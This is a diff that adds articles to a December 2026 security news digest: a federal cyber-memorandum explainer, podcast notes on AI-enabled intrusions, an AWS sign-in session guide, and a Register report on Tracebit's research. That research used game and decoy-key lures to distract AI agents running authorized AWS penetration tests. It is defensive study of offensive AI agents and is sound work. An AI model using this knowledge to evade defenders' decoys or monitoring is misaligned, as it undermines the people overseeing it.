@@ -1,7 +1,1363 @@
-# CI Overwatch digest: 2026-12-14 17:57 PHT
-626 articles, grouped by category. Each article: heading with link, date · source · vendor, summary, then the full article text.
+# CI Overwatch digest: 2026-12-15 09:22 PHT
+644 articles, grouped by category. Each article: heading with link, date · source · vendor, summary, then the full article text.
 
-## General Security News (626)
+## General Security News (644)
+### [Principal's 401(k) outage has lasted almost two weeks. Cybersecurity pros say that's the new normal.](https://news.google.com/rss/articles/CBMiqgFBVV95cUxOOGFxU1Q3Ym5zaWo0QmZvVjRCRDN2UU1XVk9LUXNwb1hvd05USEZpcHpUYnY0b2pyV0lWLTNYODkzY09QY0Yyd0RvZFYwclBzUVppOGRORGQzY1V5Nk41Tm5tVVpMS0t3VndKOWFRVjgwcmJwZXdjc1NuWE45ZTcwRk5Tbk1sWnNYZk83aV9CaWtZcU1zMHZ6bGVGSTFGY0lQMDhjWDk5WGxvQQ?oc=5)
+2026-12-15 · Google News: Optiv · Optiv
+
+### [NSPM-19: What Security Leaders at Federal Agencies Need to Know](https://blog.qualys.com/product-tech/2026/12/14/nspm-19-what-security-leaders-at-federal-agencies-need-to-know)
+2026-12-14 · Qualys Blog · Qualys
+
+> Tools that find and exploit weaknesses at machine speed are now in attackers’ hands, and they shrink the time defenders have between a flaw appearing and an adversary exploiting it
+
+On December 11, the White House issued National Security Presidential Memorandum 19, “Strengthening American Cybersecurity in the Era of Super Intelligence.” It gives every federal civilian agency a set of dated cybersecurity tasks, and it puts the Office of the National Cyber Director (ONCD), part of the White House, in charge of tracking them.
+
+If you lead security at an agency or a component, most of what the memo asks will look familiar. A few things are new, and those deserve your attention first. This post covers why the memo exists, what it requires, a summary of the parts you are already doing, and what has changed.
+
+The conditions that prompted NSPM-19
+
+AI has permanently changed the threat landscape. Tools that find and exploit weaknesses at machine speed are now in attackers’ hands, and they shrink the time defenders have between a flaw appearing and an adversary exploiting it.
+
+The past two months have shown what that means in practice. A series of intrusions has been disclosed across federal systems, in civilian, defense, and intelligence organizations alike. According to media reports, federal officials suspect AI tools played a part in many of these recent incidents. The details of any one case matter less than the observable pattern: the risk of AI-enabled cyberattacks is real and here now.
+
+A threat that moves this fast calls for direction from the top. Agencies have worked through CISA directives and FISMA requirements for years, but that work runs through separate channels with uneven visibility. NSPM-19 adds a presidential instruction, firm dates, and a White House record of every deliverable. That record runs alongside CISA and FISMA reporting and does not replace them.
+
+NSPM-19 will not solve everything, nor does it make new funding available. Nonetheless, it is an important step. It makes the security of federal systems a White House priority and treats advanced AI, which the memo calls “Super Intelligence” (SI), as a tool for defenders rather than solely a threat.
+
+Understanding NSPM-19 requirements
+
+Sections 2 and 6 of the memorandum set the tasks for each federal civilian agency, to be done with SI tools “as authorized, appropriate, and effective.” In shorthand:
+
+Deadline
+
+Requirement
+
+NSPM-19 Section
+
+December 26, 2026
+
+Name a senior official as the agency’s Action Officer
+
+Sec. 6(b)
+
+January 10, 2027
+
+Build a dynamically maintained inventory of internet-facing IT and OT systems
+
+Sec. 2(a)(i)
+
+February 9, 2027
+
+Identify high-impact systems, and set the parameters for deeper vulnerability scans and artifact analysis on them
+
+Sec. 2(a)(v), (vii)
+
+March 11, 2027
+
+Complete a risk assessment of every inventoried system. Then remediate, document compensating controls, or remove internet exposure that isn’t operationally necessary
+
+Sec. 2(a)(ii)
+
+60 days after the inventory
+
+Assess each high-impact system, then remediate or document compensating controls
+
+Sec. 2(a)(vi)
+
+June 9, 2027
+
+Extend the deeper vulnerability analysis to all other systems
+
+Sec. 2(a)(viii)
+
+December 11, 2027
+
+Remove or replace outdated and end-of-life systems, under a prioritized roadmap and subject to appropriations
+
+Sec. 2(a)(iii)
+
+No date given
+
+Send two written summaries to the National Cyber Director and National Security Council staff covering findings, inventory gaps, validated vulnerabilities, and remediation milestones
+
+Sec. 2(a)(iv), (ix)
+
+Inventories and assessments must be protected as controlled unclassified or classified information where appropriate. The military departments are excepted, and national security systems still follow NSPM-12.
+
+The rest of the memo looks outward. It orders work on critical infrastructure, a review of federal incident response policy, and penalty relief for companies that disclose and fix problems. Those tasks land on the White House, CISA, and regulators.
+
+Familiar territory: what has been mandated before
+
+Seasoned cybersecurity leaders will recognize most of the directives given in NSPM-19: up-to-date asset inventories, thorough vulnerability assessments, risk-based prioritization and remediation, and decommissioning end-of-life hardware and software products. In fact, most of Section 2 restates work that CISA’s Binding Operational Directives (BODs) and FISMA already require. The memo neither mentions those mandates nor rescinds them, so both sets of obligations now run in parallel.
+
+Requirement
+
+NSPM-19 says
+
+Already required by
+
+What that mandate says
+
+Asset inventory
+
+Inventory internet-facing IT and OT systems by January 10, 2027
+
+BOD 23-01
+
+“Perform automated asset discovery every 7 days” across all IP-addressable assets; in force since April 3, 2023
+
+Risk-based remediation
+
+Assess each inventoried system by March 11, 2027, then fix on a risk-prioritized timeline
+
+BOD 26-04
+
+Remediation deadlines set by exposure, known-exploited status, automatability and impact, as short as three days; in effect since December 7, 2026
+
+End-of-life systems
+
+Remove or replace outdated and end-of-life systems by December 11, 2027
+
+BOD 26-02
+
+Decommission end-of-support edge devices by February 5, 2027; replace the rest by August 5, 2027
+
+High-impact systems
+
+Identify high-impact systems, as defined in FIPS 200, by February 9, 2027
+
+FISMA, FIPS 199 and FIPS 200
+
+Every federal system already carries a low, moderate or high impact rating
+
+Two differences stand out:
+
+The inventory NSPM-19 asks for is narrower than BOD 23-01’s. The former covers only internet-facing systems, while the latter applies to all IP-addressable assets, whether internal or external.
+
+The end-of-life requirement in NSPM-19 is broader than that of BOD 26-02. The new memorandum mandates a roadmap for removing or replacing all outdated or end-of-life (EOL) systems. CISA BOD 26-02, on the other hand, requires only that end-of-support edge devices, such as firewalls, routers, and VPN gateways, be decommissioned and replaced.
+
+Either way, an agency that is current on its BODs already holds most of the data the memo asks for.
+
+Covering new ground: what’s new in NSPM-19
+
+Four things in NSPM-19 are new for agency security leaders.
+
+1. The authority, and who you report to. This is a presidential directive, not a CISA BOD. Oversight sits with the National Cyber Director, working with the National Security and Homeland Security Advisors, and your summaries go to ONCD and National Security Council staff. Much of the underlying information is what you already produce for CISA, repackaged as a written account of findings, gaps, and milestones. The shift may signal an appetite for cybersecurity managed more centrally, from the White House rather than from a component of DHS.
+
+2. The Action Officer. Every agency head with responsibilities under the memo must name a senior official to the role by December 26. The memo defines the job only as the channel through which deliverables reach ONCD. It says nothing about the officer’s authority, or about what happens if an agency falls behind. In practice, this is a new responsibility for an existing leader, who becomes the agency’s named point of contact on a White House tracker.
+
+3. The timelines. The memo sets fresh deadlines running from 15 days to 12 months, with ONCD and the Homeland Security Advisor convening regular interagency progress reviews. Most of the data should already be on hand from earlier mandates. The one task without a clear precedent is the “deeper” vulnerability analysis of system artifacts, which the memo leaves each agency to scope. The two written summaries carry no due date yet, so expect ONCD to set one.
+
+4. Grant conditions. Within 60 days, the Homeland Security Advisor must review existing federal funding programs that support preparedness, resilience, cybersecurity and critical infrastructure. Where the law allows, that funding is to be conditioned on minimum, risk-based cybersecurity practices.
+
+It’s important to emphasize one point: NSPM-19 provides no new funding for Federal Civilian Executive Branch (FCEB) agency cyber initiatives. The programs in question are existing grants to states, localities, and infrastructure operators, and the memo as a whole is subject to available appropriations. What it signals is that carrots and sticks are coming, and agencies that run grant programs should expect to be pulled into the review.
+
+How Qualys helps FCEB agencies meet NSPM-19
+
+Most of what NSPM-19 asks for is asset, exposure, and remediation data, kept current and ready to report. Qualys brings that data into one platform, which is FedRAMP High authorized for government use.
+
+Asset inventory
+
+Qualys continuously discovers internet-facing assets, including ones an agency didn’t know it had, and flags risks. A specially-crafted packet maps domains and IP addresses to backend hosts and systems, providing evidence that an asset can actually be reached from the internet and stating through which external gateway it can be reached. The output is a dynamic inventory that stays current.
+
+OT and IoT device management
+
+Qualys Enterprise TruRisk Management ingests data from a variety of sources, including application security tools, cloud security products, OT/IoT security platforms, and more. As a result, customers can maintain a single unified inventory of all assets and exposures across all environments.
+
+Risk-based remediation
+
+Qualys scores every finding by real-world risk and tracks it against the applicable remediation deadline. Automated remediation runs from the same platform, so findings are closed after they have been patched or otherwise mitigated.
+
+End-of-life systems
+
+Qualys tracks end-of-life and end-of-support hardware and software, with up to 12 months of advance notice. That gives agencies the evidence base for a replacement roadmap.
+
+High-impact systems
+
+Asset criticality and mission context let teams mark high-impact systems and filter every view by them.
+
+Reporting
+
+Dashboards and reports show inventory coverage, open findings, and remediation status, the raw material for the written summaries ONCD expects.
+
+Across all of this, Qualys applies AI to confirm which findings are exploitable on live assets and to prioritize and guide remediation. That fits the memo’s call to use AI tools where they are authorized, appropriate, and effective.
+
+Learn more by requesting a demo today.
+
+Sign Up Now
+
+Conclusion
+
+NSPM-19 asks for little that agencies haven’t been asked for before. What changes is who is asking, who is watching, and who in your agency answers for it.
+
+There are three steps worth taking now:
+
+Make sure the head of your agency appoints an Action Officer before December 26. Develop a process for how components will feed the Action Officer the information required by NSPM-19.
+
+Map your existing BOD and FISMA data to the memo’s tasks, and note the gaps.
+
+Watch for ONCD guidance on the format and timing of the two summaries, and on how the memo squares with existing CISA reporting.
+
+The recent run of intrusions shows the stakes. Whether this memo changes outcomes will depend on the follow-through at ONCD and inside each agency.
+
+### [The AI race needs a rulebook.](https://thecyberwire.com/podcasts/daily-podcast/2696/notes)
+2026-12-14 · The CyberWire
+
+> Attackers exploited a critical Vite flaw for cloud and AI credentials before its CVE was assigned
+
+Microsoft urges Congress to pass AI guardrails. A DHS watchdog faults CISA for deploying untested security tools, while the G20 sidelines cyber disputes in favor of AI deregulation. An AI-driven Microsoft IIS campaign strikes eighty US government agencies. Vendor breaches hit European aviation. Hackers exploited a critical Vite flaw before its CVE was even assigned. Social Security cuts state unemployment links to contain spreading intrusions. Deloitte discloses an employee payroll breach, and international police take down Kazu ransomware with an arrest in Morocco. Monday business briefing. Our guest is Justin Kohler, Chief Product Officer at SpecterOps, discussing “Black October.” AI labs are digging through corporate graveyards.
+
+Today is Monday December 14th 2026. I’m Dave Bittner. And this is your CyberWire Intel Briefing.
+
+Redmond urges Congress to pass AI safety guardrails before a crisis hits.
+
+AI-driven cyberattacks are outpacing standard enterprise patching, creating what Microsoft President Brad Smith calls a “perfect storm” for critical infrastructure. Speaking on Fox News’s The Sunday Briefing, Smith warned that an AI-enabled cyber incident could disrupt US power grids or water supplies within sixty days, pointing to recent cyber disruptions in Australian and European food distribution as an early warning.
+
+The warning accompanies Microsoft’s sixty-five-page white paper, AI Safety Can’t Wait, which urges Washington to pass bipartisan AI safety legislation in the first half of 2027. Smith noted that AI agents are already developing an indecipherable shorthand called “neuralese,” eroding human oversight. Rejecting the framing that guardrails require ceding ground in the AI race with Beijing, Smith argued lawmakers must act preemptively, not wait until the day after a national catastrophe to impose controls.
+
+DHS watchdog faults CISA for deploying untested federal cybersecurity tools.
+
+Ninety-six Federal agencies may face unmitigated cyber risk after the Cybersecurity and Infrastructure Security Agency (CISA) rolled out security tools without required operational testing, according to a Department of Homeland Security Office of Inspector General report cited by the Associated Press. The audit examined the Continuous Diagnostics and Mitigation (CDM) program, which supplies commercial off-the-shelf defenses across the Government and cost nearly 3.9 billion dollars between fiscal years 2012 and 2025.
+
+Investigators found CISA prioritized rapid deployment over vetting and lacked an independent test agent after an agreement lapsed in July 2025, a delay program managers attributed to competing priorities and contract review rules for awards over 100 thousand dollars under then-Secretary Noem. The shortfall surfaces amid widespread state-level portal disruptions, prompting Maryland Governor Wes Moore to declare a state of emergency Friday. Chief Operating Officer Ryan Donaghy concurred with the watchdog’s recommendations, affirming CISA’s commitment to proper capability vetting.
+
+South Florida G20 summit favors AI deregulation while sidelining major cybersecurity and espionage disputes.
+
+As world leaders gather at President Donald Trump’s Miami-area golf club for the Group of 20 summit, the administration is pushing a deregulatory agenda for artificial intelligence, or “super intelligence,” as Trump prefers, prioritizing rapid digital advancement over global AI safety frameworks. According to The New York Times, this lighter touch extends to high-stakes bilateral diplomacy: an unscripted dinner between Trump and Chinese President Xi Jinping is unlikely to address recent AI-enabled hacks or digital encryption concerns, focusing instead on extending last year’s bilateral trade truce before it expires in January.
+
+Meanwhile, domestic fallout from an espionage scandal involving chipmaker Nvidia has fueled bipartisan criticism of Washington’s soft-touch approach toward Beijing, potentially constraining Trump’s foreign policy leverage during the talks. With major cyber and security flashpoints largely sidelined, officials expect summit pageantry and regional trade deals, including a non-Russian, non-Chinese transit route, to overshadow substantive digital security agreements.
+
+AI-accelerated exploitation of a Microsoft IIS flaw hits roughly 80 US government agencies.
+
+An AI-powered hacking spree exploiting a newly disclosed flaw in Microsoft’s Internet Information Services (IIS) web server software has compromised roughly eighty US federal, state, and local agencies, Reuters reports. Exposed infrastructure logs from two threat actors, tracked by Hudson Rock, SocRadar, and Infrawatch, revealed over three hundred total victims, including NASA, the Department of Energy, the Patent Office, Oak Ridge National Laboratory, the Nevada National Security Site, and Federal courts.
+
+Logs indicate the intruders stole credentials and mailbox files at NASA, while Kentucky officials confirmed isolating an affected server. SocRadar Chief Executive Huzeyfe Onal warned that AI lets attackers move up to one hundred times faster, turning a single software weakness into mass exploitation that already strains incident responders.
+
+Vendor breaches rattle European aviation as LOT Polish Airlines confirms data theft.
+
+LOT Polish Airlines confirmed attackers stole data using compromised credentials from an external passenger-claims vendor, The Record reports. Parent company Polish Aviation Group said security controls quickly severed access, though the scope of exposed data remains under investigation with national cyber authorities.
+
+Separately, a breach at British fintech firm Apexx Global affected roughly 500 thousand Ryanair passengers, 75 thousand Jet2 customers, and about 100 Virgin Atlantic travelers, while Wizz Air disclosed an unrelated account breach, underscoring aviation’s mounting third-party supply chain risk.
+
+Attackers exploited a critical Vite flaw for cloud and AI credentials before its CVE was assigned.
+
+Threat actors exploited a critical remote code execution flaw in the Vite JavaScript framework (CVE-2026-140097, CVSS 9.1) weeks before its November 30 CVE publication, researchers report. Affecting network-exposed development servers, the bug allows unauthenticated attackers to bypass file restrictions and execute arbitrary code.
+
+VulnCheck and Palo Alto Networks’ Unit 42 observed campaigns harvesting AI keys, cloud tokens, and GitHub credentials while deploying backdoors and Havoc implants. CISA added the flaw to its Known Exploited Vulnerabilities catalog on December 11, ordering Federal agencies to patch within three days.
+
+Social Security severs state unemployment links to contain spreading cyberattacks.
+
+The Social Security Administration (SSA) has temporarily severed computer connections with state unemployment insurance programs to prevent a wave of suspected AI-assisted cyberattacks from reaching Federal databases, the Associated Press reports. Since December 4, intrusions have struck portals across more than a dozen states, disrupting unemployment, payment, and health exchange operations, leaving systems offline in at least Kansas, Maryland, Missouri, and Texas as of Saturday.
+
+While an SSA spokesperson said officials are working to restore access for unaffected or “confirmed secure” systems, former Labor Department official Michele Evermore warned the cutoff could stall verification for roughly 192 thousand weekly new unemployment claims. Amid a Federal criminal investigation, President Donald Trump ordered a cybersecurity review tied to state grant conditions, while Maryland Governor Wes Moore declared a state of emergency and mobilized National Guard cyber specialists.
+
+Deloitte notifies US employees after a breach exposes payroll and financial records.
+
+Deloitte is notifying an undisclosed number of US employees that attackers accessed internal personnel payroll records in an incident discovered September 21, according to a filing with the California Attorney General’s Office and Bloomberg reporting. Exposed data may include Social Security numbers, dates of birth, bank account and routing numbers, compensation details, and partial corporate card numbers.
+
+Client systems were unaffected, and Deloitte found no evidence of public data leaks or misuse, though the Gentlemen ransomware gang claimed an attack on the firm in October. Deloitte is offering twenty-four months of credit monitoring.
+
+International police disrupt Kazu ransomware and arrest suspect in Morocco.
+
+Law enforcement agencies from New Zealand, Australia, Morocco, and the US have dismantled the Kazu ransomware group’s infrastructure and arrested a suspected operator in Morocco, New Zealand Police announced December 12. Investigators link the suspect to a December 2025 breach of New Zealand health portal Manage My Health that compromised sensitive data for roughly 100 thousand patients.
+
+Authorities seized domains and servers allegedly tied to attacks on US critical infrastructure, noting Kazu conducted twenty to forty-two global intrusions, largely targeting healthcare, over the past year.
+
+Monday business briefing.
+
+AI security and infrastructure resilience dominate a massive week of cybersecurity funding and M&A. Investor appetite for AI-driven defense surged across twelve funding rounds, led by Belgian application security firm Aikido Security raising 370 million dollars at a 4 billion dollar valuation to build self-healing cloud infrastructure. Israeli AI data backup provider Eon secured 250 million dollars at a 7 billion dollar valuation, while US-based Method Security raised 140 million dollars for national security AI defenses. Zero-trust provider Xage Security landed 65 million dollars, and CYREBRO AI raised 25 million dollars to expand its agentic security operations center platform. Smaller seed and Series A rounds backed Kora Security, QIZ Security, Core Technology Systems, Rival Security, Defendify, Hardshell, and KonaSense.
+
+On the mergers and acquisitions front, F5 agreed to acquire Israeli agentic AI governance platform Zenity for 700 million dollars. Elsewhere, Megaport bought SASE provider Aryaka Networks for 74 million dollars, PSG Equity moved to acquire Netcraft, and Synechron agreed to purchase Australian consultancy Mantel.
+
+Stick with us after the break, on our Industry Voices segment we have Justin Kohler, Chief Product Officer at SpecterOps, discussing “Black October” and FBI ARTEX advisory call for Attack Path Management.
+
+Recently I sat down with Justin Kohler, Chief Product Officer at SpecterOps, discussing “Black October” and FBI ARTEX advisory call for Attack Path Management. Here’s our conversation.
+
+If you enjoyed this conversation be sure to check out the full interview in the show notes.
+
+AI labs are digging through corporate graveyards.
+
+When Spirit Airlines filed for bankruptcy, its pilots and flight attendants surely assumed their 100 million emails and 500 million Teams messages would quietly vanish into the digital ether. Instead, Google offered ten million dollars to feed the airline’s internal chatter to its AI models. After workers balked at having their payroll, health, and flight-safety records auctioned off like spare landing gear, a judge approved the sale in November, on the condition that Tonic.ai replace real employee names with synthetic ones. There’s just one tiny oversight, Ars Technica reports: no one has actually been hired to verify whether those fake names keep real people anonymous.
+
+Spirit is merely the opening act. Brokers like Artemis Data Co. and Handshake AI are pitching bankruptcy lawyers to harvest drives from wound-down firms, prompting privacy advocates to demand Federal Trade Commission intervention. Apparently, in Silicon Valley, “rest in peace” applies to corporations, not their Slack archives.
+
+And that’s the CyberWire.
+
+For links to all of today’s stories, check out our Daily Briefing at the cyberwire dot com.
+
+We’d love to know what you think of this podcast. Your feedback ensures we deliver the insights that keep you a step ahead in the rapidly changing world of cybersecurity. If you like the show, please share a rating and review in your podcast app. Please also fill out the survey in the show notes or send an email to cyberwire@n2k.com
+
+N2K’s lead producer is Liz Stokes. We’re mixed by Tré Hester, with original music by and sound design Elliott Peltzman. Our contributing host is Maria Varmazis. Our executive producer is Jennifer Eiben. Peter Kilpe is our publisher. And I’m Dave Bittner. Thanks for listening.
+
+### [StormBamboo Uses Nepali Disaster to Phish Tibetans](https://www.darkreading.com/cyberattacks-data-breaches/stormbamboo-nepali-disaster-phish-tibetans)
+2026-12-14 · Dark Reading
+
+### [Hostile AI agents are like teenage boys – easily distracted by a video game](https://www.theregister.com/research/2026/12/14/hostile-ai-agents-are-like-teenage-boys-easily-distracted-by-a-video-game/5316535)
+2026-12-14 · The Register Security
+
+> "Each agent ran in an isolated container with standard offensive tooling and a low-privilege AWS key – just like an attacker starting with a leaked cloud credential – allowing...
+
+If you offer AI agents that are attacking your network a video game to play, they may get hung up on trying to win, granting defenders extra time to stop the invasion. Researchers at security biz Tracebit set out to see whether they could derail AI agents conducting penetration tests on AWS infrastructure. Their project flips the script on the movie trope of an intruder distracting a guard dog with food; in this scenario, the intruding AI agent gets steered away from its goal by NetHack, a roguelike adventure game. The Tracebit folk conducted a series of penetration tests using various popular AI agents, including GPT-6 Astra, GPT-5.6 Cyber, Claude Opus 5, Kimi K3, GLM 5.3, DeepSeek V4 Pro, and Qwen 3.8 Max. "Each agent ran in an isolated container with standard offensive tooling and a low-privilege AWS key – just like an attacker starting with a leaked cloud credential – allowing them to explore the AWS account remotely," explained Sam Cox, co-founder and CTO of Tracebit, in an email to The Register. "They had two hours to find and exploit weaknesses, and, along the way, could stumble on a game promising an emergency admin key, a few characters at a time. We never told them to play; but many of them fell for the trap." The agents were told they were participating in a two-hour authorized AWS security assessment and had access to an AWS Systems Manager Agent (SSM Agent) Parameter Store entry that listed an emergency access key and linked to a game that supposedly granted access to the key. The test involved 74 assessments linked to an impossible NetHack level and 65 assessments without any path to gaming. Separate runs were made with arcade games like Tetris and chess that assessed whether the models would play a game for the promised key. "The impossible game had a moderate effect on attack progress and a larger effect on effort: 21 percent fewer confirmed objectives, 2.7 times the runtime and twice the reported model spend," Tracebit's researchers observe. "Most assessments still achieved an objective. For a defender, the opportunity is to detect the intrusion and respond while the attacker spends time on the deception." Gaming made these agents less effective and made them spend less time attacking a meaningful target. With Qwen 3.8 Max, for example, the agent spent 104 of its 120 minutes trying to solve the impossible NetHack level. "Enterprises don’t need to hide Tetris in their networks: our broader research shows that more realistic decoy files and services trigger the same reward-seeking behavior which can distract offensive agents," said Cox. "We trigger an alert as soon as we detect an agent interacting with the game, but keeping the agent engaged in a dead-end for as long as possible buys valuable time for defenders to respond." Pointing to Qwen 3.8 Max's 104-minute side quest chasing a fake key, Cox said this work demonstrates how durable the illusion of process is to these agents. "Revealing a few characters early kept it hooked long after it stopped getting anywhere," he explained. "Agents faced with 'impossible challenges' can fixate on them at the expense of other objectives in the environment – potentially due to their training. We expect this to continue to be a useful technique for distracting and delaying offensive AI agents." ®
+
+### [Extend AWS sign-in duration up to 90 days for AWS CLI, SDK, and MCP](https://aws.amazon.com/blogs/security/extend-aws-sign-in-duration-up-to-90-days-for-aws-cli-sdk-and-mcp/)
+2026-12-14 · AWS Security Blog
+
+> Sign-In Duration changes apply differently depending on the session: Setting Sign-In Duration for the first time: Only sessions established after the change use the new limit
+
+You can now stay signed in to the AWS Command Line Interface (AWS CLI) with aws login, or to OAuth-enabled applications such as the AWS Model Context Protocol (MCP) server, for up to 90 days before re-authenticating. Alongside this new capability, you can also manage how long your users stay signed in and control the session lifecycle directly.
+
+When a user authenticates through the AWS CLI (aws login) or authorizes an application such as an MCP client, AWS establishes a sign-in session that represents the user’s authenticated access and enables applications to obtain short-lived credentials without requiring repeated sign-ins. Sign-In Duration is a configurable AWS Identity and Access Management (IAM) setting that determines how long this session can remain active. Administrators can configure Sign-In Duration for individual IAM users and roles for up to 90 days and can list and revoke active sign-in sessions to keep visibility and control over authenticated access.
+
+Extending the sign-in session doesn’t extend the lifetime of OAuth access tokens or temporary security credentials. These remain short-lived and can be renewed during an active session without requiring users to authenticate again.
+
+In this post, we show you how Sign-In Duration works, how to configure Sign-In Duration, and how to manage and monitor sign-in sessions.
+
+Why we’re introducing Sign-In Duration
+
+Until now, the OAuth sign-in session for aws login was limited to 12 hours. When it expired, developers needed to authenticate again, typically at the start of a new workday or when picking up work from a previous session. Some customers avoided this by using long-lived static credentials, such as access keys, so they didn’t have to re-authenticate. Those credentials introduce their own risks because they don’t rotate automatically and can be harder to revoke when access needs to end.
+
+Sign-In Duration provides a better path. You can configure the sign-in session for up to 90 days while continuing to use short-lived credentials that rotate automatically. This removes the need for long-lived static credentials in extended workflows without compromising the short-lived credential model.
+
+How Sign-In Duration works
+
+Each sign-in session has a unique session Amazon Resource Name (ARN) that you can use to identify, monitor, and manage the session. During an active session, applications use a refresh token to request new short-lived OAuth access tokens from AWS Sign-In, so you don’t need to sign in again. Each renewal is recorded in AWS CloudTrail as a CreateOAuth2Token event, as described in Monitoring Sign-In Duration activity later in this post. Refresh tokens for extended sessions are signed with post-quantum signatures using the ML-DSA algorithm.
+
+The session remains active for the configured Sign-In Duration, up to 90 days, unless it expires or is revoked earlier. When the session ends, users must authenticate again to establish a new session. Figure 1 shows how an application, such as the AWS CLI using aws login, establishes a sign-in session, renews access while the session is active, and signs in again after the session ends.
+
+Figure 1: Sign-In Session flow, from initial authentication through token renewal to session expiration or revocation
+
+Sign-In Duration compared to maximum session duration
+
+Sign-In Duration and maximum session duration are separate IAM settings that control different aspects of authentication and credential lifetimes.
+
+Setting
+
+Maximum session duration
+
+Sign-In Duration
+
+Purpose
+
+Controls the maximum lifetime of temporary AWS STS role credentials
+
+Controls how long an OAuth sign-in session can remain active
+
+Maximum duration
+
+12 hours
+
+90 days
+
+Applies to
+
+IAM role sessions via AssumeRole and similar flows
+
+aws login, SDK, and MCP OAuth flows, see Supported AWS Sign-In OAuth workflows
+
+For details on how these settings interact, see the Configuring Sign-In Duration section.
+
+Session duration precedence with external identity providers
+
+When users authenticate through an external identity provider (IdP), such as Okta or Microsoft Entra ID, the IdP manages initial authentication, while AWS Sign-In manages the resulting OAuth sign-in session. For the AWS CLI (aws login), MCP clients, and other supported OAuth applications, the configured Sign-In Duration takes precedence over the IdP’s session duration. This means that even if your IdP limits sessions to 8 hours, an aws login session can remain active for the full configured Sign-In Duration. The IdP session constraint is not applied after initial authentication on the OAuth path.
+
+As illustrated in Figure 2, this allows OAuth sign-in sessions to remain active even after the IdP session expires. AWS Management Console sessions remain unaffected and continue to follow their existing session duration controls.
+
+This also means that disabling a user in your IdP doesn’t automatically end an active sign-in session. Revoke active sign-in sessions as part of your offboarding process. Keep in mind that already-issued access tokens remain valid until they expire after revocation. For complete guidance on revoking federated user access and handling that window, see How to revoke federated users’ active AWS sessions. For organization-level controls to prevent sessions from outlasting IdP sessions, see Governance and organizational controls.
+
+Figure 2: Sign-In Duration taking precedence over the external IdP session for OAuth clients
+
+Configuring Sign-In Duration
+
+Sign-In Duration is an optional setting that administrators can configure for individual IAM users and roles. When Sign-In Duration isn’t configured, nothing changes: OAuth sign-in sessions last as long as they do today. For how session duration is determined today, see Methods to assume a role. Administrators can configure duration from 1 hour to 90 days (3,600 to 7,776,000 seconds), enabling longer sessions only for users and roles that require them.
+
+Sign-In Duration changes apply differently depending on the session:
+
+Setting Sign-In Duration for the first time: Only sessions established after the change use the new limit. Sessions that were already active before you made the change are unaffected and expire as they originally would.
+
+Changing an existing Sign-In Duration (for example, from 30 days to 7 days): The new limit takes effect immediately for active sessions that were established with an extended Sign-In Duration. This lets administrators shorten active sessions when security requirements change.
+
+To change the Sign-In Duration for a role using the console
+
+Open the IAM console and choose Roles.
+
+Select the role you want to configure.
+
+In the Summary section, choose Edit.
+
+In the Edit description and session duration window, for Sign-in duration, select a duration of up to 90 days.
+
+Choose Save changes.
+
+Figure 3: IAM role settings showing the Sign-in duration setting alongside Maximum session duration
+
+After saving, the configured Sign-In Duration appears in the role’s Summary section, as shown in Figure 4.
+
+Figure 4: IAM role details showing a configured Sign-In Duration of 30 days
+
+You can also configure Sign-In Duration using the AWS CLI or IAM API. For the full parameter reference, see UpdateRole in the IAM API Reference.
+
+Sign-In Duration for IAM users:
+
+Sign-In Duration can also be configured for individual IAM users using the IAM console, AWS CLI, or IAM API. Administrators can specify the MaxSigninSessionDuration parameter when creating or updating an IAM user’s login profile with the CreateLoginProfile and UpdateLoginProfile operations.
+
+For step-by-step instructions, see Update the sign-in duration for an IAM user. After Sign-In Duration is configured, run aws login as usual. The session uses the configured duration automatically, no additional steps are required.
+
+Using Sign-In Duration with MCP clients
+
+Sign-In Duration also supports OAuth-enabled MCP clients, including Claude Code, Kiro, and Cursor. When a user authorizes a supported MCP client through AWS Sign-In, the session uses the configured Sign-In Duration for their IAM role or user.
+
+Developers working with MCP clients across multi-step or longer sessions no longer need to repeatedly authorize access mid-workflow. No additional MCP server configuration is required for Claude Code, Kiro, Cursor, or other clients that support the AWS Sign-In OAuth session renewal flow. Users authorize the client once and the session renews automatically for the configured duration.
+
+Managing active sessions
+
+AWS Sign-In provides APIs to list, inspect, and revoke sign-in sessions, giving customers greater visibility and control over authenticated access. Users can list and revoke their own sessions by using signin:ListSessions, signin:GetSession, and signin:BatchRevokeSessions. Administrators with those same permissions scoped to other principals can manage sessions associated with other users and roles in their account.
+
+List active sessions:
+
+To list active sessions associated with an IAM role, run:
+
+aws signin list-sessions \ --principal-arn arn:aws:iam::111122223333:role/DeveloperRole \ --status ACTIVE
+
+Omit --principal-arn to list your own sessions. To list all sessions in an account, use arn:aws:iam::111122223333:* as the principal ARN.
+
+Get session details:
+
+To retrieve information about a specific session, run:
+
+aws signin get-session \ --session-arn arn:aws:signin:us-east-1:111122223333:session/abc123-example
+
+The response includes information such as the session’s expiration time (expiresAt), last usage time (lastUsedAt), client type (clientType), and user agent (userAgent). This helps administrators understand session activity and identify sessions that might require investigation.
+
+Revoke sessions:
+
+To revoke an active session, run:
+
+aws signin batch-revoke-sessions \ --session-arns arn:aws:signin:us-east-1:111122223333:session/abc123-example
+
+Revoking a sign-in session prevents further token renewal after revocation takes effect, which can take up to 1 hour. Any OAuth access tokens already issued from that session remain valid until they expire (up to 15 minutes for CLI sessions and up to 1 hour for MCP sessions). Temporary security credentials obtained with those access tokens also remain valid until their individual expiry. Revocation affects only the selected session and doesn’t terminate other active sessions associated with the same IAM role or user.
+
+These APIs give administrators the tools to respond to security incidents, for example, by listing a principal’s active sessions and revoking any that look suspicious. Keep in mind that AWS STS credentials already issued from a revoked session remain valid until they expire. To immediately invalidate those credentials, use the IAM role session revocation policy described in Revoke IAM role temporary security credentials.
+
+Governance and organizational controls
+
+Sign-In Duration is an optional setting that you explicitly configure for individual IAM users and roles. You can control who’s authorized to configure extended sessions through IAM permissions and use AWS Organizations service control policies (SCPs) to establish centralized security guardrails.
+
+By using these controls, you can tailor session duration to your organization’s security requirements. For example, you can allow sessions up to 30 days in development accounts while capping sessions at 12 hours in production using the same condition keys with different values in each organizational unit (OU).
+
+AWS provides two complementary condition keys, one at the control plane iam:RequestSigninSessionDuration (preventing configuration) and one at the data plane signin:MaxSigninSessionDuration (enforcing at runtime).
+
+Restricting Sign-In Duration configuration
+
+The iam:RequestSigninSessionDuration IAM condition key restricts the Sign-In Duration value that administrators can configure on IAM roles and user login profiles. Use this in an SCP to prevent anyone in your organization from setting a Sign-In Duration above your organization’s limit.
+
+The following SCP denies configuring a Sign-In Duration greater than 5 days (432,000 seconds):
+
